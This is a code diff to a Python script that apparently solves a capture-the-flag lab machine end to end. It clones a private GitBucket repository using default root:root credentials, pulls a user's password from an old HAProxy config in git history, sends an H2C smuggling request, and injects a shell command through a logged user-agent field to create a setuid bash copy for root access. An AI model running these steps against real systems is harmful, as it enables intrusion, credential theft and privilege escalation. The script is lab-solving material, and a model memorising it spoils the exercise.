@@ -99,10 +99,8 @@ def h2c_request(url, cookie, timeout=25):
     output = result.stdout
     if result.returncode:
         raise RuntimeError("H2C request failed: " + output[-2500:])
-    if ":status: 200" not in output and ":status: 200" not in output.lower():
-        # hyper-h2 versions may render the status header without a colon.
-        if "200" not in output[:1200]:
-            raise RuntimeError("H2C response was not HTTP 200: " + output[-2000:])
+    if not re.search(r":status:\s*200\b", output):
+        raise RuntimeError("H2C response was not HTTP 200: " + output[-2000:])
     return output
 
 
@@ -129,24 +127,22 @@ def main():
 
     # 1. Recover the Margo password from GitBucket's original private history.
     clone_dir = Path(tempfile.mkdtemp(prefix="caption-git-")) / "portal"
-    clone_url = GITBUCKET + "/git/root/Caption-Portal.git"
-    run(["git", "clone", clone_url, str(clone_dir)], timeout=60, check=False,
-        env={**os.environ, "GIT_TERMINAL_PROMPT": "0"})
-    # Git's credential helper is not used; embed the original GitBucket account
-    # only for this one clone and keep it out of process output.
-    if not (clone_dir / ".git").is_dir():
-        shutil.rmtree(clone_dir.parent, ignore_errors=True)
-        clone_url = GITBUCKET.replace("http://", "http://root:root@", 1) + "/git/root/Caption-Portal.git"
-        run(["git", "clone", clone_url, str(clone_dir)], timeout=60)
+    # Use the original GitBucket default account to clone the private repository.
+    clone_url = GITBUCKET.replace("http://", "http://root:root@", 1) + "/git/root/Caption-Portal.git"
+    run(
+        ["git", "clone", clone_url, str(clone_dir)],
+        timeout=60,
+        env={**os.environ, "GIT_TERMINAL_PROMPT": "0"},
+    )
     initial = run(
         ["git", "rev-list", "--max-parents=0", "HEAD"],
         timeout=15,
-        check=True,
         env={**os.environ, "GIT_TERMINAL_PROMPT": "0"},
     ).stdout.strip().splitlines()[0]
     config = run(
         ["git", "show", initial + ":config/haproxy/haproxy.cfg"],
         timeout=15,
+        env={**os.environ, "GIT_TERMINAL_PROMPT": "0"},
     ).stdout
     match = re.search(r"(?m)^\s*user\s+margo\s+insecure-password\s+(\S+)\s*$", config)
     if not match:
@@ -247,6 +243,9 @@ def main():
         key_path.chmod(0o600)
         run(["ssh-keygen", "-y", "-f", str(key_path)], timeout=10)
 
+        denied = ssh_command(key_path, "test ! -r /root/root.txt && printf ROOT_FLAG_DENIED")
+        if "ROOT_FLAG_DENIED" not in denied.stdout:
+            raise RuntimeError("Margo could read the root-only Flag before escalation")
         user_result = ssh_command(key_path, "cat /home/margo/user.txt")
         user_flag = user_result.stdout.strip()
         if user_flag != EXPECTED["user"]:
@@ -284,11 +283,6 @@ def main():
                 '10.10.10.10 "user-agent":"test\\'; '
                 'cp /bin/bash /tmp/ttpbash; chmod 6777 /tmp/ttpbash #"\n'
             )
-            ssh_command(
-                key_path,
-                "cat > /tmp/caption-e2e.log",
-                timeout=10,
-            ) if False else None
             write_result = run(
                 [
                     "ssh", "-i", str(key_path), "-p", str(SSH_PORT),
